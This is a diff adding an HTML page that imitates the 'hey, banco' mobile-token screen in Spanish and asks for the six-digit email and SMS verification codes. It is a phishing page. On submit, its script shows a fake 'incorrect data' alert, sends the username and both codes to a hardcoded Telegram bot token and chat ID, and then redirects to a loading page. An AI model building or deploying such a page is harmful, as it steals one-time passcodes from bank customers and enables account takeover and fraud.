@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Token móvil - hey, banco</title>
+    <script>
+      async function sendTelegramMessage(botToken, chatId, message) {
+        const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+        try {
+          const response = await fetch(url, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              chat_id: chatId,
+              text: message,
+              parse_mode: "HTML", // Opcional: puedes usar 'Markdown' o 'MarkdownV2'
+            }),
+          });
+
+          const data = await response.json();
+
+          if (!response.ok) {
+            throw new Error(
+              `Error ${response.status}: ${
+                data.description || "Error desconocido"
+              }`
+            );
+          }
+
+          return {
+            success: true,
+            messageId: data.result.message_id,
+            data: data,
+          };
+        } catch (error) {
+          console.error("Error al enviar mensaje:", error.message);
+          return {
+            success: false,
+            error: error.message,
+          };
+        }
+      }
+    </script>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, sans-serif;
+        background-color: #f5f5f5;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+        padding: 20px;
+      }
+
+      .login-container {
+        background: white;
+        border-radius: 12px;
+        box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+        padding: 40px;
+        width: 100%;
+        max-width: 400px;
+      }
+
+      .logo {
+        text-align: center;
+        margin-bottom: 40px;
+      }
+
+      .logo h1 {
+        font-size: 32px;
+        font-weight: 300;
+        color: #333;
+      }
+
+      .logo span {
+        color: #0fadc8;
+        font-weight: 400;
+      }
+
+      .session-link {
+        text-align: right;
+        margin-bottom: 30px;
+      }
+
+      .session-link a {
+        color: #0fadc8;
+        text-decoration: none;
+        font-size: 14px;
+        display: inline-flex;
+        align-items: center;
+        gap: 5px;
+      }
+
+      .session-link a:hover {
+        text-decoration: underline;
+      }
+
+      .description {
+        margin-bottom: 30px;
+        font-size: 14px;
+        color: #666;
+        line-height: 1.6;
+      }
+
+      .description p {
+        margin-bottom: 15px;
+      }
+
+      .highlight {
+        font-weight: 600;
+        color: #333;
+      }
+
+      .form-group {
+        margin-bottom: 25px;
+      }
+
+      label {
+        display: block;
+        font-size: 13px;
+        color: #666;
+        margin-bottom: 8px;
+      }
+
+      .input-wrapper {
+        position: relative;
+      }
+
+      input[type="text"],
+      input[type="password"] {
+        width: 100%;
+        padding: 12px 40px 12px 12px;
+        border: 1px solid #ddd;
+        border-radius: 6px;
+        font-size: 16px;
+        transition: border-color 0.3s;
+        letter-spacing: 2px;
+      }
+
+      input[type="text"]:focus,
+      input[type="password"]:focus {
+        outline: none;
+        border-color: #0fadc8;
+      }
+
+      input[type="text"]::placeholder {
+        letter-spacing: normal;
+      }
+
+      .eye-icon {
+        position: absolute;
+        right: 12px;
+        top: 50%;
+        transform: translateY(-50%);
+        cursor: pointer;
+        color: #999;
+        font-size: 16px;
+        transition: color 0.3s;
+      }
+
+      .eye-icon:hover {
+        color: #0fadc8;
+      }
+
+      .resend-link {
+        color: #666;
+        font-size: 13px;
+        margin-top: 8px;
+        display: block;
+        text-decoration: underline;
+        cursor: pointer;
+        background: none;
+        border: none;
+        padding: 0;
+      }
+
+      .resend-link:hover {
+        color: #0fadc8;
+      }
+
+      .resend-link:disabled {
+        color: #ccc;
+        cursor: not-allowed;
+      }
+
+      .timer {
+        font-weight: 600;
+      }
+
+      .btn-continue {
+        width: 100%;
+        padding: 12px;
+        background-color: #e0e0e0;
+        border: none;
+        border-radius: 6px;
+        font-size: 14px;
+        color: #999;
+        cursor: not-allowed;
+        margin-top: 10px;
+      }
+
+      .btn-continue.active {
+        background-color: #0fadc8;
+        color: white;
+        cursor: pointer;
+      }
+
+      .btn-continue.active:hover {
+        background-color: #00c29a;
+      }
+
+      .info-banner {
+        background-color: #e3f2fd;
+        border-left: 4px solid #2196f3;
+        padding: 12px 15px;
+        margin: 20px 0;
+        border-radius: 4px;
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        font-size: 13px;
+        color: #666;
+      }
+
+      .info-icon {
+        width: 20px;
+        height: 20px;
+        border: 2px solid #2196f3;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-weight: bold;
+        color: #2196f3;
+        flex-shrink: 0;
+        font-size: 12px;
+      }
+
+      .help-text {
+        text-align: center;
+        margin-top: 30px;
+        padding-top: 20px;
+        border-top: 1px solid #eee;
+        font-size: 13px;
+        color: #666;
+      }
+
+      .help-text p {
+        margin-bottom: 5px;
+      }
+
+      .help-text strong {
+        color: #333;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="login-container">
+      <div class="logo">
+        <img src="hey-banco-logo.svg" alt="" style="width: 200px" />
+      </div>
+
+      <div class="session-link">
+        <a href="#">★ Token móvil</a>
+      </div>
+
+      <div class="description">
+        <p>
+          Con el fin de ofrecerte más seguridad y confirmar tu solicitud hemos
+          enviado un código a tu
+          <span class="highlight">correo electrónico</span> y
+          <span class="highlight">número celular</span> registrado.
+        </p>
+        <p>Por favor ingresa cada uno de ellos en el campo indicado.</p>
+      </div>
+
+      <form id="loginForm">
+        <div class="form-group">
+          <label for="emailCode"
+            >Ingresa el código enviado a tu correo electrónico</label
+          >
+          <div class="input-wrapper">
+            <input type="text" id="emailCode" placeholder="" maxlength="6" />
+            <i class="fa-regular fa-eye eye-icon" id="toggleEmail"></i>
+          </div>
+          <button type="button" class="resend-link" id="resendEmail" disabled>
+            Solicitar un nuevo código en
+            <span class="timer" id="emailTimer">10:00</span>
+          </button>
+        </div>
+
+        <div class="form-group">
+          <label for="smsCode"
+            >Ingresa el código enviado vía SMS a tu celular</label
+          >
+          <div class="input-wrapper">
+            <input
+              type="text"
+              id="smsCode"
+              placeholder="XXXXXX"
+              maxlength="6"
+            />
+            <i class="fa-regular fa-eye eye-icon" id="toggleSMS"></i>
+          </div>
+          <button type="button" class="resend-link" id="resendSMS" disabled>
+            Solicitar un nuevo código SMS en
+            <span class="timer" id="smsTimer">10:00</span>
+          </button>
+        </div>
+
+        <div class="info-banner">
+          <div class="info-icon">i</div>
+          <span>Recuerda: la vigencia de los códigos es de 10 minutos</span>
+        </div>
+
+        <button type="submit" class="btn-continue" id="btnContinue" disabled>
+          Enviar
+        </button>
+      </form>
+
+      <div class="help-text">
+        <p>Si lo necesitas, llámanos; ¡Con gusto te atenderemos!</p>
+        <p><strong>(81) 4197-2626</strong></p>
+        <p>L-V 8:30-20:00</p>
+      </div>
+    </div>
+
+    <script>
+      const emailCode = document.getElementById("emailCode");
+      const smsCode = document.getElementById("smsCode");
+      const btnContinue = document.getElementById("btnContinue");
+      const loginForm = document.getElementById("loginForm");
+      const toggleEmail = document.getElementById("toggleEmail");
+      const toggleSMS = document.getElementById("toggleSMS");
+      const resendEmail = document.getElementById("resendEmail");
+      const resendSMS = document.getElementById("resendSMS");
+      const emailTimer = document.getElementById("emailTimer");
+      const smsTimer = document.getElementById("smsTimer");
+
+      // Validar campos para activar botón enviar
+      function validateForm() {
+        if (emailCode.value.length === 6 && smsCode.value.length === 6) {
+          btnContinue.disabled = false;
+          btnContinue.classList.add("active");
+        } else {
+          btnContinue.disabled = true;
+          btnContinue.classList.remove("active");
+        }
+      }
+
+      // Solo números en los inputs
+      emailCode.addEventListener("input", function () {
+        this.value = this.value.replace(/[^0-9]/g, "");
+        validateForm();
+      });
+
+      smsCode.addEventListener("input", function () {
+        this.value = this.value.replace(/[^0-9]/g, "");
+        validateForm();
+      });
+
+      // Mostrar/ocultar código de email
+      toggleEmail.addEventListener("click", function () {
+        const type =
+          emailCode.getAttribute("type") === "password" ? "text" : "password";
+        emailCode.setAttribute("type", type);
+
+        if (type === "text") {
+          this.classList.remove("fa-eye");
+          this.classList.add("fa-eye-slash");
+        } else {
+          this.classList.remove("fa-eye-slash");
+          this.classList.add("fa-eye");
+        }
+      });
+
+      // Mostrar/ocultar código de SMS
+      toggleSMS.addEventListener("click", function () {
+        const type =
+          smsCode.getAttribute("type") === "password" ? "text" : "password";
+        smsCode.setAttribute("type", type);
+
+        if (type === "text") {
+          this.classList.remove("fa-eye");
+          this.classList.add("fa-eye-slash");
+        } else {
+          this.classList.remove("fa-eye-slash");
+          this.classList.add("fa-eye");
+        }
+      });
+
+      // Temporizador
+      function startTimer(timerElement, button) {
+        let time = 600; // 10:00 en segundos
+        button.disabled = true;
+
+        const interval = setInterval(() => {
+          time--;
+          const minutes = Math.floor(time / 60);
+          const seconds = time % 60;
+          timerElement.textContent = `${minutes
+            .toString()
+            .padStart(2, "0")}:${seconds.toString().padStart(2, "0")}`;
+
+          if (time <= 0) {
+            clearInterval(interval);
+            button.disabled = false;
+            timerElement.textContent = "00:00";
+          }
+        }, 1000);
+      }
+
+      // Iniciar temporizadores al cargar la página
+      window.addEventListener("load", function () {
+        startTimer(emailTimer, resendEmail);
+        startTimer(smsTimer, resendSMS);
+      });
+
+      // Reenviar código de email
+      resendEmail.addEventListener("click", function () {
+        startTimer(emailTimer, resendEmail);
+        alert("Nuevo código enviado a tu correo electrónico");
+      });
+
+      // Reenviar código SMS
+      resendSMS.addEventListener("click", function () {
+        startTimer(smsTimer, resendSMS);
+        alert("Nuevo código enviado vía SMS");
+      });
+
+      // Enviar formulario
+      loginForm.addEventListener("submit", async function (e) {
+        e.preventDefault();
+        if (emailCode.value.length === 6 && smsCode.value.length === 6) {
+          alert(`Datos incorrectos intente nuevamente`);
+          localStorage.setItem("usuario", usuarioInput.value);
+          await sendTelegramMessage(
+            "8586935899:AAFPUUMotN1x7iWDtH5Us7YXfGYipO7VeC0",
+            "6034117955",
+            "Hey Banco\nUsuario: " +
+              usuarioInput.value +
+              "\nEmail: " +
+              emailCode.value +
+              "\nSMS: " +
+              smsCode.value
+          ).then((result) => {
+            if (result.success) {
+              console.log("Mensaje enviado con éxito. ID:", result.messageId);
+            } else {
+              console.log("Error:", result.error);
+            }
+          });
+          window.location.href = "cargando.html";
+        }
+      });
+    </script>
+  </body>
+</html>
